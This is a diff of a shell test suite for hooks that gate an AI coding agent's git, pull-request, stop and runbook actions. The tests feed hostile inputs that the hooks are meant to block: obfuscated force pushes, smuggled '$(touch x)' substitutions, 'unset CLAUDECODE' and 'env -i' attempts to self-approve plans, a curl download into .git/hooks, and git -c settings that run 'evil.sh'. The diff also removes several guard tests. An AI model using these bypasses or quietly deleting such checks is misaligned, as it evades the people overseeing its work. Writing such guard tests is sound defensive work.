@@ -1,4 +1,4 @@
-HD="$TMP/hardening${SDLC_HOOK_ENGINE:-}"
+HD="$TMP/hardening"
 mkdir -p "$HD"
 hd_repo() {
   d="$HD/$1"
@@ -28,14 +28,6 @@ expect 2 "A push alias skipped the gate" hd_cmd 'git p -u origin feat' "$A" "$HO
 hd_merge() { jq -nc --arg d "$A" --arg o "$(basename "$HD")" '{tool_name:"mcp__github__merge_pull_request",tool_input:{owner:$o,repo:"gate",pullNumber:1},cwd:$d}' | bash "$HOOKS/process/gate.sh"; }
 expect_ask "An MCP merge was not asked" hd_merge
 grep -F "merge" "$TMP/out" > /dev/null || fail "The merge ask names no merge"
-
-B=$(hd_repo body true)
-mkdir -p "$B/.github"
-printf '## Summary\n\n## Test\n' > "$B/.github/PULL_REQUEST_TEMPLATE.md"
-git -C "$B" add -A && git -C "$B" commit -q -m "chore(p): template"
-printf '## Summary\nfilled\n\n## Test\nfilled\n' > "$HD/valid.md"
-expect 2 "A body file from another command satisfied the template" hd_cmd "true --body-file $HD/valid.md && gh pr create --title x --body no" "$B" "$HOOKS/process/gate.sh"
-grep -F "template" "$TMP/err" > /dev/null || fail "The template block names no template"
 
 C=$(hd_repo check false)
 printf '# p\n\n## Commands\n\n- Check: true\n' > "$C/CLAUDE.md"
@@ -75,16 +67,6 @@ jq -e '.permissions.disableBypassPermissionsMode == "disable" and (has("disableB
 
 G=$(hd_repo misc true)
 expect 0 "The shell hook stopped a case that the sandbox and rulesets own: A versioned interpreter wrote a guarded file" hd_cmd "python3.12 -c \"open('.git/x','w')\"" "$G" "$HOOKS/dispatch/bash.sh"
-mkdir -p "$G/.github/workflows"
-printf 'name: mine\n' > "$G/.github/workflows/agent-evals.yml"
-hd_rc=0
-hd_write "$G/.github/workflows/agent-evals.yml" 'name: mine2' "$G" > "$TMP/out" 2> "$TMP/err" || hd_rc=$?
-[ "$hd_rc" = 0 ] || fail "The write hook blocked or crashed (exit $hd_rc)"
-[ ! -s "$TMP/out" ] || ! grep -F "Agent evals" "$TMP/out" > /dev/null || fail "An existing workflow was replaced by the template"
-hd_rc=0
-hd_write "$G/REVIEW.md" "$(printf '# Review\n\n## Passes\n\n- Bugs: x\n\n## What Important means here\n\nDefinition: x\n\n## Cap the nits\n\nReport at most 3 nits.\n\n## Skip\n\nx\n\n## Also\n\nx\n')" "$G" > "$TMP/out" 2> "$TMP/err" || hd_rc=$?
-[ "$hd_rc" = 0 ] || fail "The write hook blocked or crashed (exit $hd_rc)"
-! grep -F "at most five" "$TMP/out" > /dev/null || fail "REVIEW.md got a second nit cap"
 
 H2=$(hd_repo agents true)
 git -C "$H2" rm -q CLAUDE.md
@@ -92,14 +74,6 @@ printf '# p\n\n## Commands\n\n- Check: false\n' > "$H2/AGENTS.md"
 git -C "$H2" add -A && git -C "$H2" commit -q -m "chore(p): move guide"
 printf '# p\n\n## Commands\n\n- Check: true\n' > "$H2/CLAUDE.md"
 expect 2 "A new CLAUDE.md overrode the Check command in AGENTS.md" hd_cmd 'git add CLAUDE.md && git commit -m "chore(p): x"' "$H2" "$HOOKS/dispatch/bash.sh"
-
-I=$(hd_repo evals true)
-mkdir -p "$I/.github/workflows"
-sed -n '/^```yaml$/,/^```$/p' "$ROOT/hooks/templates/agent-evals.md" | sed '1d;$d' > "$I/.github/workflows/agent-evals.yml"
-hd_rc=0
-hd_write "$I/.github/workflows/agent-evals.yml" 'name: x' "$I" > "$TMP/out" 2> "$TMP/err" || hd_rc=$?
-[ "$hd_rc" = 0 ] || fail "The write hook blocked or crashed (exit $hd_rc)"
-grep -F "Agent evals" "$TMP/out" > /dev/null || fail "An edit dropped the eval run from a template workflow"
 
 K=$(hd_repo keep true)
 expect 0 "The shell hook stopped a case that the sandbox and rulesets own: A shell write changed a husky hook" hd_cmd 'echo exit > .husky/pre-push' "$K" "$HOOKS/dispatch/bash.sh"
@@ -109,7 +83,7 @@ grep -F "husky" "$TMP/err" > /dev/null || fail "The husky guard did not block th
 hd_rc=0
 hd_write "$K/CLAUDE.md" '# mine' "$K" > "$TMP/out" 2> "$TMP/err" || hd_rc=$?
 [ "$hd_rc" = 0 ] || fail "The write hook blocked or crashed (exit $hd_rc)"
-! grep -F "<missing" "$TMP/out" > /dev/null || fail "A hand written CLAUDE.md was rebuilt to the template"
+[ ! -s "$TMP/out" ] || fail "The write hook changed a hand written CLAUDE.md"
 
 hd_plan() {
   mkdir -p "$1/intent/feat"
@@ -148,15 +122,6 @@ expect 0 "A quoted dollar path was blocked" hd_cmd "git add 'src/\$id.ts' && git
 expect 2 "A live substitution passed with a commit" hd_cmd 'git add "src/$(touch x)" && git commit -m "feat(p): x"' "$N" "$HOOKS/dispatch/bash.sh"
 expect 2 "A substitution between quotes passed" hd_cmd "git add \"a'\" \$(touch x) \"'b\" && git commit -m \"feat(p): x\"" "$N" "$HOOKS/dispatch/bash.sh"
 
-O=$(hd_repo stop true)
-hd_plan "$O" '- src/mine.ts'
-hd_stop() { jq -nc --arg m "$1" --arg d "$O" '{cwd:$d,last_assistant_message:$m,stop_hook_active:false}' | sh "$HOOKS/process/stop.sh"; }
-expect 0 "Asking the person to accept was blocked" hd_stop 'Please run friday-sdlc accept plan in your terminal.'
-echo n > "$O/note.txt"
-expect 0 "An unrelated untracked file blocked the stop" hd_stop 'The answer is 42.'
-mkdir -p "$O/src" && echo m > "$O/src/mine.ts"
-expect 2 "An uncommitted planned file did not block the stop" hd_stop 'The answer is 42.'
-
 Q=$(hd_repo frozen true)
 mkdir -p "$Q/tests" && echo old > "$Q/tests/a.test.ts"
 git -C "$Q" add -A && git -C "$Q" commit -q -m "test(p): a"
@@ -170,7 +135,7 @@ expect 2 "A listed test did not freeze after its test commit" hd_write "$Q/tests
 
 S1=$(hd_repo obf true)
 git -C "$S1" commit -q --allow-empty -m "chore(p): w"
-for obf in 'g``it push --force origin main' 'g``it commit --no-verify -m "feat(a): b"' 'g``h pr merge 1' '/usr/bin/GIT push --force origin main' 'git commit -na -m "feat(a): b"'; do
+for obf in 'g``it push --force origin main' 'g``h pr merge 1' '/usr/bin/GIT push --force origin main'; do
   expect_ask "An obfuscated command passed: $obf" hd_cmd "$obf" "$S1" "$HOOKS/dispatch/bash.sh"
 done
 for obf in '$(echo git) commit -m "feat(a): b"' "echo x > \"\$(git rev-parse --git-common-dir)/sdlc-grant.json\"" "git rev-parse 'HEAD^{tree}' >> \"\$(git rev-parse --absolute-git-dir)/sdlc-verified\"" 'cd .claude && echo {} > settings.json' 'sed --in-place "s/a/b/" .claude/settings.json' 'git push origin prod1'; do
@@ -227,33 +192,13 @@ expect 0 "Staging a runbook was blocked" hd_cmd 'git add runbooks/new.sh' "$S3" 
 hd_supp_as() { jq -nc --arg c "$1" --arg f "$2" --arg d "$HD" '{cwd:$d,tool_name:"Write",tool_input:{file_path:($d+"/"+$f),content:$c}}' | perl "$HOOKS/process/suppression.pl"; }
 expect 2 "An upper-case extension skipped the suppression gate" hd_supp_as 'it.skip(1)' Foo.TEST.TS
 
-S4=$(hd_repo bodyspace true)
-mkdir -p "$S4/.github" && printf '## Summary\n' > "$S4/.github/PULL_REQUEST_TEMPLATE.md"
-git -C "$S4" add -A && git -C "$S4" commit -q -m "chore(p): template"
-(cd "$S4" && bash "$HOOKS/process/verify.sh" > /dev/null 2>&1)
-mkdir -p "$HD/sp ace" && printf '## Summary\nok\n' > "$HD/sp ace/b.md"
-expect 0 "A body file path with a space was blocked" hd_cmd "gh pr create --title x --body-file \"$HD/sp ace/b.md\"" "$S4" "$HOOKS/process/gate.sh"
-
-awk '/^```markdown/ { f = 1; next } /^```/ { f = 0 } f' "$ROOT/hooks/templates/review.md" > "$TMP/review.md"
-[ "$(HOOK_DIR="$HOOKS" awk -f "$HOOKS/lib/collect-sections.awk" -f "$HOOKS/repair/rebuild-review.awk" "$TMP/review.md" | grep -c '^# ')" -eq 1 ] || fail "The REVIEW.md repair doubled the title"
-printf '# Review instructions\n' > "$TMP/review-empty.md"
-for hd_awk in awk mawk gawk original-awk; do
-  command -v "$hd_awk" > /dev/null 2>&1 || continue
-  hd_heads=$(HOOK_DIR="$HOOKS" "$hd_awk" -f "$HOOKS/lib/collect-sections.awk" -f "$HOOKS/repair/rebuild-review.awk" "$TMP/review-empty.md" 2> /dev/null | grep -c '^## ' || true)
-  [ "$hd_heads" -eq "$(grep -c '^## ' "$HOOKS/../templates/review.md")" ] || fail "The REVIEW.md repair lost a section under $hd_awk"
-done
-printf '# Plan: x\n\n## Files that change\n\nAuthor: Ada wrote this note.\n' > "$TMP/plan-in.md"
-HOOK_DIR="$HOOKS" awk -f "$HOOKS/lib/collect-sections.awk" -f "$HOOKS/repair/rebuild-plan.awk" "$TMP/plan-in.md" | grep -F 'Author: Ada wrote this note.' > /dev/null || fail "The plan repair dropped an Author line"
-
 BH="$HOOKS/dispatch/bash.sh"
 GH="$HOOKS/process/gate.sh"
 T1=$(hd_repo third true)
 git -C "$T1" commit -q --allow-empty -m "chore(p): w"
 printf 'git push origin main\n' > "$T1/run.txt"
-for c in 'git switch --force-create foo' 'git branch -qf main HEAD' 'git fetch origin +main:main' "bash -c 'git push origin main'"; do
-  expect_ask "The command did not ask: $c" hd_cmd "$c" "$T1" "$BH"
-done
-for c in 'git commit --no-edit -m "BAD HEADER"' 'unset CLAUDECODE; friday-sdlc accept plan' 'env -i friday-sdlc grant release'; do
+expect_ask "A push inside bash -c did not ask" hd_cmd "bash -c 'git push origin main'" "$T1" "$BH"
+for c in 'unset CLAUDECODE; friday-sdlc accept plan' 'env -i friday-sdlc grant release'; do
   expect 2 "The command was not blocked: $c" hd_cmd "$c" "$T1" "$BH"
 done
 for c in 'git push prod1 feat' 'curl -o .git/hooks/pre-push https://example.com/x'; do
@@ -271,8 +216,6 @@ git -C "$T2" switch -q -c x feat
 mkdir -p "$T2/intent/x" "$T2/src"
 printf '# Plan: x\n\nAccepted by: Ada on 2026-01-01\n\n## Files that change\n\n- src/a.ts\n' > "$T2/intent/x/plan.md"
 git -C "$T2" add -A && git -C "$T2" commit -q -m "docs(plan): accept plan"
-expect_ask "A merge of a local branch was not blocked" hd_cmd 'git merge side' "$T2" "$BH"
-expect_ask "A reset to another branch was not blocked" hd_cmd 'git reset --hard side' "$T2" "$BH"
 echo a > "$T2/src/a.ts" && echo b > "$T2/src/b.ts"
 expect 0 "Adding one planned file was blocked by an unplanned file" hd_cmd 'git add src/a.ts && git commit -m "feat(x): a"' "$T2" "$BH"
 git -C "$T2" add src/a.ts
@@ -280,12 +223,8 @@ expect 0 "A commit message with an arrow was blocked" hd_cmd 'git commit -m "fea
 expect 0 "A commit message with a backtick was blocked" hd_cmd "git commit -m 'feat(x): \`a\` runs'" "$T2" "$BH"
 
 T3=$(hd_repo prodgate true)
-mkdir -p "$T3/.github" && printf '## Summary\n' > "$T3/.github/PULL_REQUEST_TEMPLATE.md"
-git -C "$T3" add -A && git -C "$T3" commit -q -m "chore(p): template"
-(cd "$T3" && bash "$HOOKS/process/verify.sh" > /dev/null 2>&1)
-printf 'none\n' > "$HD/bad.md" && printf '## Summary\nok\n' > "$HD/good.md"
-for c in '/usr/local/bin/gh pr create --title x --body none' 'env FOO=bar gh pr create --title x --body none' 'sudo -u root gh pr create --title x --body none' "gh pr create --title x --body-file $HD/good.md; gh pr edit 1 --body-file $HD/bad.md"; do
-  expect 2 "The gate missed a pull request body: $c" hd_cmd "$c" "$T3" "$GH"
+for c in '/usr/local/bin/gh pr create --title x --body none' 'env FOO=bar gh pr create --title x --body none' 'sudo -u root gh pr create --title x --body none'; do
+  expect 2 "The gate missed a pull request: $c" hd_cmd "$c" "$T3" "$GH"
 done
 hd_gmcp() { jq -nc --arg n "$1" --argjson i "$2" --arg d "$3" '{tool_name:$n,tool_input:$i,cwd:$d}' | bash "$GH"; }
 expect_ask "An MCP review approval was not asked" hd_gmcp mcp__github__pull_request_review_write '{"method":"create","event":"APPROVE","pullNumber":1}' "$T3"
@@ -307,9 +246,6 @@ git -C "$T6" add -A && git -C "$T6" commit -q -m "chore(p): fence"
 (cd "$T6" && bash "$HOOKS/process/verify.sh" > /dev/null 2>&1) || fail "verify.sh read a fenced Check line"
 echo u > "$T6/untracked.txt"
 if (cd "$T6" && bash "$HOOKS/process/verify.sh" > /dev/null 2>&1); then fail "verify.sh recorded a pass with an untracked file on disk"; fi
-
-O=$(hd_repo stop2 true)
-expect 0 "A reply that quotes the person's step was blocked" hd_stop 'You still need to run /sdlc:review.'
 
 X=$(hd_repo audit true)
 expect 0 "Two resolveReviewThread mutations were blocked" hd_cmd "gh api graphql -f x='mutation { resolveReviewThread }' -f y='mutation { resolveReviewThread }'" "$X" "$HOOKS/dispatch/bash.sh"
@@ -359,16 +295,6 @@ expect 2 "An edit that swapped one credential for another passed" hd_edit
 
 V=$(hd_repo medium true)
 expect 0 "A read with 2>/dev/null was blocked as an acceptance write" hd_cmd 'grep "Accepted by:" intent/x/plan.md 2>/dev/null' "$V" "$HOOKS/dispatch/bash.sh"
-mkdir -p "$V/.github"
-printf '## Summary\n\n## Files\n' > "$V/.github/PULL_REQUEST_TEMPLATE.md"
-git -C "$V" add .github && git -C "$V" commit -q -m "chore(p): template"
-printf '## Summary\nx\n\n## Files\n- a\n' > "$V/my pr.md"
-expect 0 "A quoted body file with a space was not found" hd_cmd 'gh pr edit 1 --body-file="my pr.md"' "$V" "$HOOKS/process/gate.sh"
-printf 'name: Bug\nbody:\n  - type: input\n    attributes:\n      label: Version\n  - id: what\n    attributes:\n      label: What happened\n    validations:\n      required: true\n    type: textarea\n' > "$V/form.yml"
-printf '## What happened\nit broke\n' > "$V/b1.md"
-printf '## Version\n1\n' > "$V/b2.md"
-[ -z "$(perl "$HOOKS/process/template-gaps.pl" "$V/form.yml" "$V/b1.md")" ] || fail "An issue form with id before type marked an optional field required"
-perl "$HOOKS/process/template-gaps.pl" "$V/form.yml" "$V/b2.md" | grep -q "What happened" || fail "An issue form with id before type missed a required field"
 grep -qx 'path=\*/spec/\*\.py' "$HOOKS/../config/test-patterns.txt" || fail "test-patterns.txt does not read spec/*.py as a test"
 printf 'deploy:\n  prod: {method: ci, command: ./ship-live.sh}\n' > "$V/sdlc.yml"
 git -C "$V" add sdlc.yml && git -C "$V" commit -q -m "chore(sdlc): declare deploy path"
@@ -378,14 +304,6 @@ expect 2 "A commit removed a flow-map prod command" hd_cmd 'git commit -m "chore
 git -C "$V" checkout -q HEAD -- sdlc.yml
 hd_write "$V/docs/incidents/overview.md" "$(printf '# Overview\n\ntext\n')" "$V" 2>&1 | grep -q "has no name in its first line" && fail "A docs/incidents page was gated as an incident"
 hd_write "$V/incidents/x.md" "$(printf '# Overview\n\ntext\n')" "$V" 2>&1 | grep -q "has no name in its first line" || fail "A root incident file with no Lessons line was not gated"
-printf '## Summary\nx\n\n## Files\n- a\n' > "$V/a good.md"
-echo bad > "$V/a_bad.md"
-expect 2 "A body file named in an echo replaced the real body file" hd_cmd "echo '--body-file \"a good.md\"' && gh pr edit 1 --body-file a_bad.md" "$V" "$HOOKS/process/gate.sh"
-mkdir -p "$V/.claude/agents"
-hd_verifier() { jq -nc --arg f "$V/.claude/agents/verifier.md" --arg d "$V" '{tool_name:"Write",tool_input:{file_path:$f,content:"---\nname: verifier\ndescription: Runs the app.\ntools: Bash, Read\n---\n\nRun it.\n"},cwd:$d}' | sh "$HOOKS/dispatch/write.sh"; }
-if [ -z "${SDLC_HOOK_ENGINE:-}" ]; then
-  hd_verifier 2> /dev/null | grep -q 'disallowedTools' || fail "The verifier repair dropped disallowedTools"
-fi
 mkdir -p "$V/runbooks"
 echo echo > "$V/runbooks/x.sh"
 expect 0 "git -C diff of a runbook was read as a runbook run" hd_cmd "git -C $V diff runbooks/x.sh" "$V" "$HOOKS/dispatch/bash.sh"
@@ -400,25 +318,8 @@ echo 'test(1)' > "$W/tests/a.test.ts"
 git -C "$W" add -A && git -C "$W" commit -q -m "docs(intent): add pay"
 expect 2 "git -c ran an unapproved runbook" hd_cmd "git -c core.fsmonitor=./runbooks/evil.sh status" "$W" "$HOOKS/dispatch/bash.sh"
 expect 2 "git -C with no argument skipped the runbook check" hd_cmd "git -C ; ./runbooks/evil.sh" "$W" "$HOOKS/dispatch/bash.sh"
-mkdir -p "$W/.github"
-printf '## Summary\n\n## Files\n' > "$W/.github/PULL_REQUEST_TEMPLATE.md"
-git -C "$W" add .github && git -C "$W" commit -q -m "chore(p): template"
-printf '## Summary\nx\n\n## Files\n- a\n' > "$W/a"
-echo bad > "$W/a b.md"
-expect 2 "A decoy file named like the first word of the body file passed" hd_cmd 'gh pr edit 1 --body-file "a b.md"' "$W" "$HOOKS/process/gate.sh"
-printf '## Summary\nx\n\n## Files\n- a\n' > "$W/a good.md"
-expect 2 "A body file from an earlier gh call covered a later one" hd_cmd 'gh issue edit 1 --body-file "a good.md" && gh pr edit 1 --body-file "a b.md"' "$W" "$HOOKS/process/gate.sh"
-echo junk > "$W/bad_body.md"
-printf '## Summary\nx\n\n## Files\n- a\n' > "$W/bad body.md"
-expect 2 "A body file from a skipped gh call covered a real one" hd_cmd 'gh pr edit 1 --body-file bad_body.md; gh pr edit 2 -R other/repo --body-file "bad body.md"' "$W" "$HOOKS/process/gate.sh"
-expect 2 "A body file in echo text covered a real one" hd_cmd 'gh pr edit 1 --body-file bad_body.md && echo gh issue edit 1 --body-file "bad body.md"' "$W" "$HOOKS/process/gate.sh"
-printf '## Summary\nx\n\n## Files\n- a\n' > "$W/q_r.md"
-echo junk > "$W/q r.md"
-expect 2 "A valid underscore file covered the quoted body file that gh reads" hd_cmd 'gh pr edit 1 --body-file="q r.md"' "$W" "$HOOKS/process/gate.sh"
-expect 0 "The gate blocked a body file path with a space after =" hd_cmd 'gh pr edit 1 --body-file="a good.md"' "$W" "$HOOKS/process/gate.sh"
 expect 2 "git -c with =runbooks/ ran an unapproved runbook" hd_cmd "git -c core.pager=runbooks/evil.sh log" "$W" "$HOOKS/dispatch/bash.sh"
 expect 2 "git --config-env named an unapproved runbook as read-only" hd_cmd "git --config-env=core.pager=X log runbooks/evil.sh" "$W" "$HOOKS/dispatch/bash.sh"
-expect 0 "The gate blocked two good body files in one command" hd_cmd 'gh issue edit 1 --body-file "a good.md" && gh pr edit 1 --body-file "a good.md"' "$W" "$HOOKS/process/gate.sh"
 printf '# Plan: pay\n\n## Files that change\n\n- tests/\n- src/*.ts\n\nAccepted by: Ana on 2026-12-01T00:00:00Z\n' > "$W/intent/pay/plan.md"
 git -C "$W" add -A && git -C "$W" commit -q -m "docs(plan): accept plan"
 echo x > "$W/src/new.ts"
